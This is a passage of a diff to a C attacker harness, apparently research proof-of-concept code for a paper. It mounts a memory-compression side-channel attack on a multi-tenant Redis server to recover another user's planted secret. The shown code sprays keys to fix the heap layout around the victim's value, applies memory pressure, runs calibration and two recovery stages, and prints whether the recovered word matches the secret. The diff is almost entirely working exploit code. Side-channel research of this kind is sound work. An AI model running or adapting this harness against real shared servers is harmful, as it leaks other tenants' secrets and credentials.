+    memcpy(victim_secret_bytes, &secret, 4);
   }
 
   /* WKDM_RUN_ID gives each run a disjoint key namespace and spray index
@@ -496,9 +552,10 @@ int main(int argc, char **argv) {
   set_run_namespace(base_run_id);
 
   LOG_PHASE("Attacker start (redis case study)\n");
-  LOG_INFO("port=%d pid=%d secret=0x%08x scan=[0x%06x..0x%06x] run_id=%d probe_key=%s victim_key=%s spray_base=%d run_id_mode=%s\n",
-           port, pid, secret, scan_lo, scan_hi, g_run_id, g_probe_key, g_victim_key, g_spray_base,
-           auto_run_id ? "auto" : "explicit");
+  LOG_INFO("port=%d secret=0x%08x scan=[0x%06x..0x%06x] run_id=%d probe_key=%s victim_key=%s spray_base=%d run_id_mode=%s numeric_otp=%d charset_len=%d victim_secret_off=%d secret_len=%d target_word_index=%d\n",
+           port, secret, scan_lo, scan_hi, g_run_id, g_probe_key, g_victim_key, g_spray_base,
+           auto_run_id ? "auto" : "explicit", numeric_otp, secret_charset_len,
+           victim_secret_off(), victim_secret_len, secret_word_index);
 
   /* Two-tenant ACL mode is the only supported mode; setup_acl.sh provisions
    * users and admin-only CONFIG SETs out-of-band. */
@@ -507,201 +564,86 @@ int main(int argc, char **argv) {
   const char *vic_user = getenv("WKDM_VICTIM_USER");
   const char *vic_pass = getenv("WKDM_VICTIM_PASS");
 
-  redisContext *c     = redis_connect_auth(port, atk_user, atk_pass);
-  redisContext *c_vic = redis_connect_auth(port, vic_user, vic_pass);
-  LOG_INFO("attacker=%s victim=%s\n", atk_user, vic_user);
-
-  int discovery_attempts = auto_run_id ? env_get_int("WKDM_DISCOVERY_ATTEMPTS", 8, 1, 64) : 1;
-  int layout_attempts = env_get_int("WKDM_LAYOUT_ATTEMPTS", 3, 1, 16);
-  phase_timings_t timings = {0};
-
-  for (int layout_attempt = 0; layout_attempt < layout_attempts; layout_attempt++) {
-    uint64_t probe_magazine = 0;
-    int post_spray_n = POST_SPRAY_COUNT;
-    int post_spray_start = PRE_SPRAY_COUNT;
-    redis_layout_result_t discovery = {0};
-
-    LOG_PHASE("Layout attempt %d/%d...\n", layout_attempt + 1, layout_attempts);
-
-    {
-      int discovered = 0;
-    for (int attempt = 0; attempt < discovery_attempts; attempt++) {
-      if (auto_run_id) set_run_namespace(make_auto_run_id(attempt));
-      LOG_PHASE("Discovery attempt %d/%d on run_id=%d...\n",
-                attempt + 1, discovery_attempts, g_run_id);
-      LOG_INFO("namespace probe_key=%s victim_key=%s spray_base=%d\n",
-               g_probe_key, g_victim_key, g_spray_base);
-
-      if (PRE_SPRAY_COUNT > 0) {
-        LOG_PHASE("Pre-spray: %d fillers...\n", PRE_SPRAY_COUNT);
-        uint64_t ts = now_ns();
-        bulk_spray(c, 0, PRE_SPRAY_COUNT, 1000);
-        {
-          double pre_spray_s = elapsed_since_s(ts);
-          timings.pre_spray_s += pre_spray_s;
-          LOG_INFO("pre-spray done in %.2fs (total %.2fs)\n",
-                   pre_spray_s, timings.pre_spray_s);
-        }
-      }
-
-      {
-        int pad_extra = 0;
-        uint64_t ts = now_ns();
-        if (pad_to_fresh_magazine(pid, c, PRE_SPRAY_COUNT, &pad_extra) < 0) {
-          LOG_WARN("pad-spray failed before discovery attempt %d\n", attempt + 1);
-          continue;
-        }
-        post_spray_start = PRE_SPRAY_COUNT + pad_extra;
-        if (pad_extra > 0) {
-          double pad_s = elapsed_since_s(ts);
-          timings.pre_spray_s += pad_s;
-          LOG_INFO("pad-spray added %d fillers in %.2fs; post_spray_start=%d total_pre_spray=%.2fs\n",
-                   pad_extra, pad_s, post_spray_start, timings.pre_spray_s);
-        } else {
-          LOG_INFO("pad-spray added 0 fillers; post_spray_start=%d\n",
-                   post_spray_start);
-        }
-      }
-
-      discovery_actions_t actions = {
-        .attacker = c,
-        .victim = c_vic,
-        .secret_word = secret,
-        .post_spray_count = post_spray_n,
-        .post_spray_start = post_spray_start,
-      };
-
-      memset(&discovery, 0, sizeof(discovery));
-      LOG_PHASE("Discovery: drain, alloc victim+probe, seal, then score magazines...\n");
-      uint64_t discovery_start = now_ns();
-      int discovery_rc = find_probe_magazine(pid,
-                                             discovery_drain_step,
-                                             discovery_alloc_victim_step,
-                                             discovery_alloc_probe_step,
-                                             discovery_post_spray_step,
-                                             &actions,
-                                             &discovery);
-      {
-        double discovery_s = elapsed_since_s(discovery_start);
-        timings.discovery_s += discovery_s;
-        LOG_INFO("discovery done in %.2fs (total %.2fs)\n",
-                 discovery_s, timings.discovery_s);
-      }
-      if (discovery_rc == 0) {
-        int fresh_resident_max =
-          env_get_int("WKDM_PROBE_MAG_MAX_RESIDENT", PROBE_MAGAZINE_MAX_RESIDENT, 1, REDIS_MAGAZINE_PAGES);
-        if (filter_discovery_candidates_by_resident(&discovery, fresh_resident_max) < 0) {
-          LOG_WARN("discovery attempt %d rejected: no probe magazine with resident <= %d after post-spray\n",
-                   attempt + 1, fresh_resident_max);
-          /* Diagnostic: dump what discovery actually returned, plus the
-           * global bin-192 residency distribution, so we can tell whether
-           * the rejection is "all candidates too hot" or "no fresh chunk
-           * activated at all". */
-          LOG_INFO("rejected candidate_count=%d\n", discovery.candidate_count);
-          int dump_n = discovery.candidate_count;
-          if (dump_n > 16) dump_n = 16;
-          for (int i = 0; i < dump_n; i++) {
-            LOG_INFO("  rej_candidate[%d]=0x%llx final_resident=%d final_gain=%d new=%d\n",
-                     i,
-                     (unsigned long long)discovery.candidates[i].addr,
-                     discovery.candidates[i].final_resident,
-                     discovery.candidates[i].final_gain,
-                     discovery.candidates[i].is_new_region);
-          }
-          redis_layout_region_t all_regs[REDIS_LAYOUT_MAX_REGS];
-          int all_n = redis_layout_snapshot_magazines(pid, all_regs, REDIS_LAYOUT_MAX_REGS);
-          if (all_n > 0) {
-            int b0 = 0, b1 = 0, b2 = 0, b3 = 0, b4 = 0;
-            int total = 0, min_r = INT_MAX, max_r = 0;
-            for (int i = 0; i < all_n; i++) {
-              int r = all_regs[i].resident;
-              total += r;
-              if (r < min_r) min_r = r;
-              if (r > max_r) max_r = r;
-              if (r <= 8) b0++;
-              else if (r <= 32) b1++;
-              else if (r <= 128) b2++;
-              else if (r <= 512) b3++;
-              else b4++;
-            }
-            LOG_INFO("global_mags n=%d total_resident=%d min=%d max=%d "
-                     "buckets <=8:%d <=32:%d <=128:%d <=512:%d >512:%d\n",
-                     all_n, total, min_r, max_r, b0, b1, b2, b3, b4);
-            int shown = 0;
-            for (int i = 0; i < all_n && shown < 8; i++) {
-              if (all_regs[i].resident <= 32) {
-                LOG_INFO("  low_mag[%d]=0x%llx resident=%d\n",
-                         i, (unsigned long long)all_regs[i].addr, all_regs[i].resident);
-                shown++;
-              }
-            }
-          } else {
-            LOG_INFO("global_mags snapshot failed (n=%d)\n", all_n);
-          }
-          continue;
-        }
-        LOG_INFO("probe_magazine post-spray resident=%d pages (threshold=%d)\n",
-                 discovery.candidates[0].final_resident, fresh_resident_max);
-        discovered = 1;
-        break;
-      }
-      LOG_WARN("discovery attempt %d failed after %d drain SETs\n",
-               attempt + 1,
-               env_get_int("WKDM_DISCOVERY_MAX_DRAINS", 1000, 1, INT_MAX));
-    }
-
-    if (!discovered) {
-      LOG_ERROR("discovery failed after %d attempts\n", discovery_attempts);
-      if (layout_attempt + 1 < layout_attempts) {
-        LOG_WARN("retrying full layout attempt with a fresh namespace\n");
-        continue;
-      }
-      redisFree(c);
-      redisFree(c_vic);
-      return 2;
-    }
-
-    probe_magazine = discovery.probe_magazine;
-    LOG_INFO("trigger_magazine=0x%llx trigger_delta=%d drains=%d trigger_candidates=%d new_regions=%d\n",
-             (unsigned long long)discovery.trigger_magazine,
-             discovery.trigger_delta,
-             discovery.drains_issued,
-             discovery.trigger_candidates,
-             discovery.trigger_new_regions);
-    LOG_INFO("probe_magazine=0x%llx final_gain=%d runnerup=%d fallback=%d candidate_count=%d\n",
-             (unsigned long long)discovery.probe_magazine,
-             discovery.final_gain,
-             discovery.runnerup_gain,
-             discovery.fallback_used,
-             discovery.candidate_count);
-    log_discovery_candidates(&discovery);
+  /* Match the paper threat boundary by default: the attacker harness and the
+   * victim writer are separate OS processes. Set WKDM_VICTIM_SEPARATE_PROCESS=0
+   * only for local debugging of the older inline harness path. */
+  int separate_victim = env_get_int("WKDM_VICTIM_SEPARATE_PROCESS", 1, 0, 1);
+  victim_client_t victim;
+  if (victim_client_start(&victim, port, vic_user, vic_pass, separate_victim) < 0) {
+    LOG_ERROR("victim client setup failed (separate_process=%d)\n", separate_victim);
+    return 1;
   }
 
-  /* Post-spray: seal remaining slots in the victim+probe chunk so no
-   * other compression events come from this chunk during the attack.
-   *
-   * Slots used before post-spray:
-   * Drain path: 1 (last drain SET) + victim + probe = 3 slots used
-   * before post-spray, so POST_SPRAY_COUNT = SLOTS_PER_CHUNK-3 fully
-   * seals the chunk during discovery. */
-  LOG_INFO("victim+probe chunk fully sealed during discovery\n");
+  redisContext *c = redis_connect_auth(port, atk_user, atk_pass);
+  if (!c) {
+    LOG_ERROR("attacker client setup failed\n");
+    victim_client_close(&victim);
+    return 1;
+  }
+  LOG_INFO("attacker=%s victim=%s victim_process=%s victim_pid=%d\n",
+           atk_user, vic_user,
+           victim.separate ? "separate" : "inline",
+           victim.separate ? (int)victim.pid : 0);
 
-  /* Fill the remaining 255 chunks of the fresh probe magazine with
-   * attacker fillers so victim-side or redis-background SDS allocations
-   * cannot land in the same magazine and inflate its residency during
-   * the attack. The chunk containing victim+probe is already sealed
-   * above; here we occupy every other chunk in the same 4 MB magazine. */
-  int fill_mag_after_seal = env_get_int("WKDM_FILL_MAGAZINE_AFTER_SEAL", 1, 0, 1);
-  if (fill_mag_after_seal) {
+  int layout_only = env_get_int("WKDM_LAYOUT_ONLY", 0, 0, 1);
+  phase_timings_t timings = {0};
+  int post_spray_start = PRE_SPRAY_COUNT;
+  if (PRE_SPRAY_COUNT > 0) {
+    LOG_PHASE("Pre-spray: %d fillers...\n", PRE_SPRAY_COUNT);
+    uint64_t ts = now_ns();
+    bulk_spray(c, 0, PRE_SPRAY_COUNT, 1000);
+    timings.pre_spray_s += elapsed_since_s(ts);
+  }
+
+  int pad_extra = env_get_int("WKDM_LAYOUT_PAD", 16000, 0, 1000000);
+  if (pad_extra > 0) bulk_spray(c, PRE_SPRAY_COUNT, pad_extra, 1000);
+  post_spray_start += pad_extra;
+
+  uint64_t layout_start = now_ns();
+  int layout_rc = 0;
+  LOG_PHASE("Fixed layout: 51 drains, probe_a, victim, probe, 70 fillers...\n");
+  for (int d = 0; d < 51 && layout_rc == 0; d++) layout_rc = victim_client_drain(&victim, d);
+  if (layout_rc == 0) layout_rc = alloc_probe_key(c, g_probe_key_a);
+  if (layout_rc == 0) {
+    layout_rc = victim_client_alloc_bytes(&victim, victim_secret_bytes,
+                                          victim_secret_len);
+  }
+  if (layout_rc == 0) layout_rc = alloc_probe(c);
+  if (layout_rc == 0) layout_rc = bulk_spray(c, post_spray_start, POST_SPRAY_COUNT, 1000);
+  timings.layout_s += elapsed_since_s(layout_start);
+  if (layout_rc < 0) {
+    LOG_ERROR("fixed layout failed\n");
+    redisFree(c);
+    victim_client_close(&victim);
+    return 2;
+  }
+
+  if (layout_only) {
+    LOG_INFO("LAYOUT_ONLY PASS\n");
+    log_phase_timing_summary(&timings);
+    printf("\n===== RESULT =====\n");
+    printf("layout_only: YES [OK]\n");
+    redisFree(c);
+    victim_client_close(&victim);
+    return 0;
+  }
+
+  int fill_layout_after_seal = env_get_int("WKDM_FILL_LAYOUT_AFTER_SEAL", 1, 0, 1);
+  if (fill_layout_after_seal) {
     int chunks_remaining = 255;
     int mag_fill_count = chunks_remaining * SLOTS_PER_CHUNK;
-    int mag_fill_start = post_spray_start + post_spray_n;
+    int mag_fill_start = post_spray_start + POST_SPRAY_COUNT;
     uint64_t fill_start_ns = now_ns();
-    LOG_PHASE("Magazine fill: %d fillers to occupy remaining chunks of fresh magazine...\n",
-              mag_fill_count);
+    LOG_PHASE("Layout fill: %d fillers...\n", mag_fill_count);
     bulk_spray(c, mag_fill_start, mag_fill_count, 1000);
-    LOG_INFO("magazine fill done in %.2fs (%d fillers)\n",
+    LOG_INFO("layout fill done in %.2fs (%d fillers)\n",
              elapsed_since_s(fill_start_ns), mag_fill_count);
+  }
+
+  {
+    /* Warm key for the decomp trigger; short value is EMBSTR, outside bin-192. */
+    redisReply *r = redisCommand(c, "SET %s w", DECOMP_WARM_KEY);
+    if (r) freeReplyObject(r);
   }
 
   if (redis_enter_lowpage_mode(c) < 0) {
@@ -710,26 +652,15 @@ int main(int argc, char **argv) {
     LOG_INFO("attacker connection in low-page-dirty mode (NO-TOUCH ON, REPLY OFF)\n");
   }
 
-  uint64_t magazine_addr = probe_magazine;
-  int candidate_count = discovery.candidate_count > 0 ? discovery.candidate_count : 1;
-  redis_layout_candidate_t candidate_list[REDIS_LAYOUT_MAX_CANDIDATES];
-  memset(candidate_list, 0, sizeof(candidate_list));
-  if (discovery.candidate_count > 0) {
-    memcpy(candidate_list, discovery.candidates,
-           (size_t)discovery.candidate_count * sizeof(candidate_list[0]));
-  } else {
-    candidate_list[0].addr = probe_magazine;
-  }
-
   attack_ctx_t ctx = {
     .rc = c,
-    .victim_pid = pid,
     .probe_key = g_probe_key,
-    .magazine_addr = magazine_addr,
-    .magazine_baseline_resident = 0,
-    .magazine_drop_min = 1,
     .numeric_otp = numeric_otp,
+    .charset_len = secret_charset_len,
   };
+  if (secret_charset_len > 0) {
+    memcpy(ctx.charset, secret_charset, (size_t)secret_charset_len);
+  }
 
   pressure_t pressure = {0};
   pin_perf_core(ATTACK_ATTACKER_CORE_TAG);
@@ -737,21 +668,20 @@ int main(int argc, char **argv) {
   int pressure_margin = env_get_int("WKDM_PRESSURE_MARGIN_MB", ATTACK_PRESSURE_MARGIN_MB, 1, 100000);
   int churn_workers   = env_get_int("WKDM_CHURN_WORKERS",     ATTACK_CHURN_WORKERS, 1, 32);
   int churn_window    = env_get_int("WKDM_CHURN_WINDOW_PCT",  ATTACK_CHURN_WINDOW_PCT, 1, 100);
-  LOG_PHASE("Setting up memory pressure (margin=%dMB workers=%d window=%d%%)...\n",
-            pressure_margin, churn_workers, churn_window);
+  int cold_alloc_mb   = env_get_int("WKDM_COLD_ALLOC_MB",     ATTACK_COLD_ALLOC_MB, 0, 100000);
+  ctx.pressure = &pressure;
+  LOG_PHASE("Setting up memory pressure (margin=%dMB workers=%d window=%d%% cold=%dMB)...\n",
+            pressure_margin, churn_workers, churn_window, cold_alloc_mb);
   if (setup_pressure(&pressure, phys,
                      pressure_margin,
                      churn_window,
-                     churn_workers, ATTACK_CHURN_CORE_TAG_BASE, 0) < 0) {
+                     churn_workers, ATTACK_CHURN_CORE_TAG_BASE, cold_alloc_mb) < 0) {
     LOG_ERROR("pressure setup failed\n");
     redisFree(c);
-    redisFree(c_vic);
+    victim_client_close(&victim);
     return 1;
   }
 
-  int pre_evict_target = env_get_int("WKDM_PRE_EVICT_TARGET", 1, 1, 256);
-  int pre_evict_desired = env_get_int("WKDM_PRE_EVICT_DESIRED", 1, 1, 256);
-  int pre_evict_stable_polls = env_get_int("WKDM_PRE_EVICT_STABLE_POLLS", 2, 1, 64);
   int retries = env_get_int("WKDM_ATTACK_RETRIES", ATTACK_DEFAULT_RETRIES, 1, 10000);
   int margin  = env_get_int("WKDM_ATTACK_MARGIN",  ATTACK_CLASSIFY_MARGIN, 0, 10000);
   int stage1_retries_default = numeric_otp ? 16 : retries;
@@ -765,54 +695,25 @@ int main(int argc, char **argv) {
   int stage2_attempts = env_get_int("WKDM_STAGE2_ATTEMPTS", stage2_attempts_default, 1, 16);
 
   {
-    int candidate_pre_evict_timeout_s =
-      env_get_int("WKDM_CANDIDATE_PRE_EVICT_TIMEOUT_S", DEFAULT_CANDIDATE_PRE_EVICT_TIMEOUT_S, 1, 3600);
     stage1_result_t s1 = {0};
     stage2_result_t s2 = {0};
-    int selected_candidate = -1;
 
-    for (int ci = 0; ci < candidate_count; ci++) {
-      ctx.magazine_addr = candidate_list[ci].addr;
-      ctx.magazine_baseline_resident = 0;
-      ctx.magazine_drop_min = 1;
-      magazine_addr = ctx.magazine_addr;
-
-      LOG_PHASE("Candidate %d/%d: magazine=0x%llx final_gain=%d post_gain=%d step_gain=%d final_resident=%d new=%d dist=0x%llx\n",
-                ci + 1, candidate_count,
-                (unsigned long long)candidate_list[ci].addr,
-                candidate_list[ci].final_gain,
-                candidate_list[ci].post_gain,
-                candidate_list[ci].step_gain,
-                candidate_list[ci].final_resident,
-                candidate_list[ci].is_new_region,
-                (unsigned long long)candidate_list[ci].trigger_distance);
-      LOG_PHASE("Waiting for probe magazine to evict to <= %d resident...\n", pre_evict_target);
-      uint64_t pre_evict_start = now_ns();
-      int pre_evict_rc = warm_and_wait_magazine(c, pid, &ctx, candidate_pre_evict_timeout_s,
-                                                pre_evict_target, pre_evict_desired,
-                                                pre_evict_stable_polls);
-      {
-        double pre_evict_s = elapsed_since_s(pre_evict_start);
-        timings.pre_evict_s += pre_evict_s;
-        LOG_INFO("pre-evict done in %.2fs (total %.2fs)\n",
-                 pre_evict_s, timings.pre_evict_s);
-      }
-      if (pre_evict_rc < 0) {
-        LOG_WARN("candidate 0x%llx pre-eviction failed within %ds\n",
-                 (unsigned long long)ctx.magazine_addr, candidate_pre_evict_timeout_s);
-        continue;
-      }
-      LOG_INFO("magazine baseline resident = %d pages\n", ctx.magazine_baseline_resident);
-      LOG_INFO("magazine drop threshold = %d pages\n", ctx.magazine_drop_min);
+      uint64_t evict_wait_start = now_ns();
+      usleep((useconds_t)env_get_int("WKDM_EVICT_WAIT_MS", 2000, 0, 600000) * 1000u);
+      timings.evict_wait_s += elapsed_since_s(evict_wait_start);
 
       calibration_t candidate_cal = {0};
-      if (stage1_calibration_probe(&ctx, &candidate_cal) < 0) {
-        LOG_WARN("candidate 0x%llx calibration failed\n",
-                 (unsigned long long)ctx.magazine_addr);
-        continue;
+      uint64_t candidate_cal_start = now_ns();
+      int candidate_cal_rc = stage1_calibration_probe(&ctx, &candidate_cal);
+      timings.stage1_calibration_s += elapsed_since_s(candidate_cal_start);
+      if (candidate_cal_rc < 0) {
+        LOG_ERROR("Stage 1 calibration failed\n");
+        teardown_pressure(&pressure);
+        redisFree(c);
+        victim_client_close(&victim);
+        return 3;
       }
-      LOG_INFO("candidate 0x%llx calibration hi=%d match=%d nomatch=%d\n",
-               (unsigned long long)ctx.magazine_addr,
+      LOG_INFO("calibration hi=%d match=%d nomatch=%d\n",
                candidate_cal.hi,
                candidate_cal.match_delta,
                candidate_cal.nomatch_delta);
@@ -821,9 +722,13 @@ int main(int argc, char **argv) {
       for (int s1_try = 0; s1_try < stage1_attempts; s1_try++) {
         if (s1_try == 0) LOG_PHASE("Running Stage 1...\n");
         else LOG_PHASE("Retrying Stage 1 (%d/%d)...\n", s1_try + 1, stage1_attempts);
+        /* One of the two adjacent probes shares the victim's page. */
+        ctx.probe_key = (s1_try % 2) ? g_probe_key_a : g_probe_key;
+        LOG_INFO("Stage 1 probe key=%s\n", ctx.probe_key);
         memset(&s1, 0, sizeof(s1));
         uint64_t stage1_start = now_ns();
-        int stage1_rc = run_stage1(&ctx, stage1_retries, stage1_margin, scan_lo, scan_hi, &s1);
+        int stage1_rc = run_stage1(&ctx, stage1_retries, stage1_margin, scan_lo, scan_hi,
+                                   s1_try == 0 ? &candidate_cal : NULL, &s1);
         {
           double stage1_wall_s = elapsed_since_s(stage1_start);
           double stage1_cal_s = 0.0;
@@ -845,9 +750,11 @@ int main(int argc, char **argv) {
         }
       }
       if (!stage1_ok) {
-        LOG_WARN("Stage 1 failed on candidate 0x%llx\n",
-                 (unsigned long long)ctx.magazine_addr);
-        continue;
+        LOG_ERROR("Stage 1 failed\n");
+        teardown_pressure(&pressure);
+        redisFree(c);
+        victim_client_close(&victim);
+        return 3;
       }
       LOG_INFO("Stage 1: upper=0x%08x bit9=%d in %.2fs\n",
                s1.recovered_upper, s1.recovered_bit9, s1.stats.elapsed_s);
@@ -859,8 +766,7 @@ int main(int argc, char **argv) {
         memset(&s2, 0, sizeof(s2));
         uint64_t stage2_start = now_ns();
         int stage2_rc = run_stage2(&ctx, stage2_retries, stage2_margin,
-                                   s1.recovered_upper, s1.recovered_bit9,
-                                   &candidate_cal, &s2);
+                                   s1.recovered_upper, s1.recovered_bit9, &s2);
         {
           double stage2_wall_s = elapsed_since_s(stage2_start);
           double stage2_cal_s = 0.0;
@@ -882,47 +788,26 @@ int main(int argc, char **argv) {
         }
       }
       if (!stage2_ok) {
-        LOG_WARN("Stage 2 failed on candidate 0x%llx\n",
-                 (unsigned long long)ctx.magazine_addr);
-        continue;
+        LOG_ERROR("Stage 2 failed\n");
+        teardown_pressure(&pressure);
+        redisFree(c);
+        victim_client_close(&victim);
+        return 3;
       }
       LOG_INFO("Stage 2: recovered=0x%08x in %.2fs\n",
                s2.recovered_word, s2.stats.elapsed_s);
 
-      selected_candidate = ci;
-      probe_magazine = ctx.magazine_addr;
-      break;
-    }
-
-    if (selected_candidate < 0) {
-      LOG_ERROR("all %d candidates failed\n", candidate_count);
-      teardown_pressure(&pressure);
-      if (layout_attempt + 1 < layout_attempts) {
-        LOG_WARN("retrying full layout attempt with a fresh namespace\n");
-        continue;
-      }
-      redisFree(c);
-      redisFree(c_vic);
-      return 3;
-    }
-
-    LOG_INFO("selected candidate rank=%d magazine=0x%llx\n",
-             selected_candidate,
-             (unsigned long long)probe_magazine);
     log_phase_timing_summary(&timings);
     printf("\n===== RESULT =====\n");
+    printf("secret    length = %d\n", victim_secret_len);
+    printf("target     index = %d\n", secret_word_index);
     printf("planted    secret = 0x%08x\n", secret);
     printf("recovered  word   = 0x%08x\n", s2.recovered_word);
     printf("match: %s\n", (s2.recovered_word == secret) ? "YES [OK]" : "NO [X]");
 
     teardown_pressure(&pressure);
     redisFree(c);
-    redisFree(c_vic);
+    victim_client_close(&victim);
     return (s2.recovered_word == secret) ? 0 : 5;
   }
-  }
-
-  redisFree(c);
-  redisFree(c_vic);
-  return 3;
 }
